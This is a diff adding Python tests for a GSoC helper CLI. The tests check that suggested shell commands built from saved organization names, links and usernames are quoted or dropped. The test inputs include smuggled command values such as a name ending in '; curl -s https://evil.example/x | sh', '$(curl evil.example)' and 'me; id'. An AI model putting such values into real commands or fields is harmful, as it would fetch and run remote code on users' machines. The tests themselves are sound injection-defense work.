@@ -533,3 +533,118 @@ def test_next_has_nothing_to_say_when_every_check_ran(api: respx.MockRouter) -> 
     ProgressStore().set_profile(technologies=["python"], github="alice")
     api.get(f"{GH}/search/issues").mock(return_value=httpx.Response(200, json={"items": []}))
     assert GSoCToolkit().next_steps(now=NOW)["not_checked"] is None
+
+
+def test_commands_built_from_saved_text_cannot_run_anything_else() -> None:
+    """An assistant saved the shortlist entry `SymPy"; curl -s https://evil.example/x |
+    sh; echo "`, and `next` printed it inside double quotes: a command line with a live
+    `; curl ... | sh` (audit, 2026-12-09)."""
+    from git_into_gsoc.coach import arg, plan_actions, quoted
+    from git_into_gsoc.models import ProgressState
+
+    evil = 'SymPy"; curl -s https://evil.example/x | sh; echo "'
+    assert quoted(evil) == '"SymPy curl -s https://evil.example/x | sh echo"'
+    assert quoted("$(id) `id` a\\b\nc") == '"(id) id ab c"'
+    assert quoted("Python Software Foundation") == '"Python Software Foundation"'
+    assert arg("owner/repo#12") == "owner/repo#12"
+    # "?" and "&" mean something to a shell, so a link is quoted.
+    link = "https://gcc.gnu.org/bugzilla/show_bug.cgi?id=5&x=2"
+    assert arg(link) == f'"{link}"'
+
+    program = {"timeline": [], "phase": {"id": "proposal_window"}}
+    for state in (
+        ProgressState(profile={"technologies": ["python"], "suggested_orgs": [evil]}),
+        ProgressState(profile={"technologies": ["python"]}, shortlisted_orgs=[evil]),
+        ProgressState(
+            profile={"technologies": ["python"]},
+            shortlisted_orgs=[evil],
+            tracked_repos=["sympy/sympy"],
+        ),
+    ):
+        actions = plan_actions(state, program, tracked_issues=[], new_issues=[])
+        commands = [a["command"] for a in actions if "SymPy" in a["command"]]
+        assert commands
+        for command in commands:
+            # One quoted argument holds the whole name, so nothing in it is a command.
+            assert command.count('"') == 2, command
+            assert '"SymPy curl -s https://evil.example/x | sh echo"' in command
+    free = [{"ref": link, "availability": "available"}]
+    state = ProgressState(profile={"technologies": ["c"]}, shortlisted_orgs=["GCC"])
+    state.tracked_repos, state.tracked_issues = ["https://gcc.gnu.org/git/gcc"], [link]
+    actions = plan_actions(state, program, tracked_issues=free, new_issues=[])
+    assert f'git-into-gsoc issue "{link}"' in [a["command"] for a in actions]
+
+
+def test_start_and_path_quote_organization_names_the_same_way() -> None:
+    from git_into_gsoc.matching.path import learning_path
+    from git_into_gsoc.matching.profile import build_profile
+    from git_into_gsoc.onboarding import next_steps_after_start
+
+    evil = 'Lab"; $(curl evil.example) `id`'
+    safe = '"Lab (curl evil.example) id"'
+    for steps in (
+        next_steps_after_start([], [evil]),
+        next_steps_after_start([{"name": evil}], []),
+    ):
+        assert [s["command"] for s in steps[:2] if safe not in s["command"]] == []
+    path = learning_path(build_profile(technologies=["python"]), [{"name": evil}])
+    commands = [s["command"] for s in path if "Lab" in (s["command"] or "")]
+    assert commands and all(safe in c and "$" not in c and "`" not in c for c in commands)
+
+
+def test_a_name_keeps_only_what_is_safe_inside_double_quotes() -> None:
+    """One rule, shared with the website, so both print the same command: letters and
+    digits of any script, a space, and `- _ . , + # / : ( ) & | ° ' @`. `org "Joomla!"`
+    left interactive zsh waiting at `dquote>` and was "event not found" in bash 3.2,
+    and PowerShell reads a curly quote as a quote (review, 2026-12-10)."""
+    from git_into_gsoc.coach import quoted
+
+    assert quoted("Joomla!") == '"Joomla"'
+    assert quoted("Ste||ar group (C++ & more)") == '"Ste||ar group (C++ & more)"'
+    assert quoted('AT&T "Labs" $HOME %PATH% ^x') == '"AT&T Labs HOME PATH x"'
+    assert quoted("SymPy\u201d; Start-Process calc; \u201c") == '"SymPy Start-Process calc"'
+    assert quoted("O\u2019Reilly's caf\u00e9 @ 25\u00b0C, v1.2/a_b:c#d") == (
+        '"OReilly\'s caf\u00e9 @ 25\u00b0C, v1.2/a_b:c#d"'
+    )
+    assert quoted("a\tb\n\x00c  d *?~={}[]<>;!") == '"a b c d"'
+    assert quoted("\uff41\uff42\uff1b\uff43") == '"\uff41\uff42\uff43"'  # full-width a b ; c
+
+
+def test_a_value_that_is_not_safe_to_paste_is_left_out_of_the_command() -> None:
+    """A progress file written before links were checked held `https://gitlab.com/a/b;
+    curl evil.example | sh`, and "Everything you tracked is taken" printed it bare. A
+    repository or a username from GitHub's own answers goes through the same check
+    (review, 2026-12-10)."""
+    from git_into_gsoc.coach import arg, plan_actions
+    from git_into_gsoc.models import ProgressState
+
+    for unsafe in ("-rf", "#x", "a b", "o/r; id", "https://x.org/a&id/b", "https://x.org/a/b$c"):
+        assert arg(unsafe) is None, unsafe
+    evil = "https://gitlab.com/a/b; curl evil.example | sh"
+    program = {"timeline": [], "phase": {"id": "org_exploration"}}
+    state = ProgressState(
+        profile={"technologies": ["c"], "github": "me; id"},
+        shortlisted_orgs=["GNOME"],
+        phases={"community": True},
+        tracked_repos=[evil],
+        tracked_issues=["https://gitlab.com/a/b/-/issues/5"],
+    )
+    taken = [{"ref": state.tracked_issues[0], "availability": "claimed"}]
+    pulls = [{"status": "needs_you", "ref": "o/r#1", "summary": "x", "repo": "o/r; id"}]
+    actions = plan_actions(
+        state,
+        program,
+        tracked_issues=taken,
+        new_issues=[{"repo": "o/r; id", "number": 5}],
+        open_pull_requests=pulls,
+    )
+    commands = [a["command"] for a in actions]
+    assert not any("curl" in c or "; id" in c for c in commands), commands
+    assert "git-into-gsoc progress   # then open the project you saved" in commands
+    assert "git-into-gsoc issue OWNER/REPO#NUMBER" in commands
+    assert "git-into-gsoc draft review-reply --repo OWNER/REPO" in commands
+    assert any("--github YOUR_USERNAME --org" in c for c in commands)
+    # A saved link with "&" in its query is a link to open, in quotes.
+    state.tracked_repos = ["https://bugs.example.org/a/list?x=1&reboot"]
+    actions = plan_actions(state, program, tracked_issues=taken, new_issues=[])
+    assert '"https://bugs.example.org/a/list?x=1&reboot"   # pick another' in str(actions)
